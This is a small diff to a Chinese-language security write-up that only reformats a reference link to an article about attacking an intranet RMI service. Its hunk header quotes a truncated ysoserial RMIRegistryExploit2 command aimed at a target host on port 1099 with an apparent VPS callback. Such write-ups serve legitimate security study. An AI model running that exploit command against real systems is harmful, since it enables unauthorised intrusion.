@@ -197,4 +197,4 @@ java -cp ysoserial.jar ysoserial.exploit.RMIRegistryExploit2 target_ip 1099 vps_
 
 ### 参考
 
-- [一次攻击内网rmi服务的深思](http://www.codersec.net/2018/09/%E4%B8%80%E6%AC%A1%E6%94%BB%E5%87%BB%E5%86%85%E7%BD%91rmi%E6%9C%8D%E5%8A%A1%E7%9A%84%E6%B7%B1%E6%80%9D/)这篇文章。
+[一次攻击内网rmi服务的深思](http://www.codersec.net/2018/09/%E4%B8%80%E6%AC%A1%E6%94%BB%E5%87%BB%E5%86%85%E7%BD%91rmi%E6%9C%8D%E5%8A%A1%E7%9A%84%E6%B7%B1%E6%80%9D/)
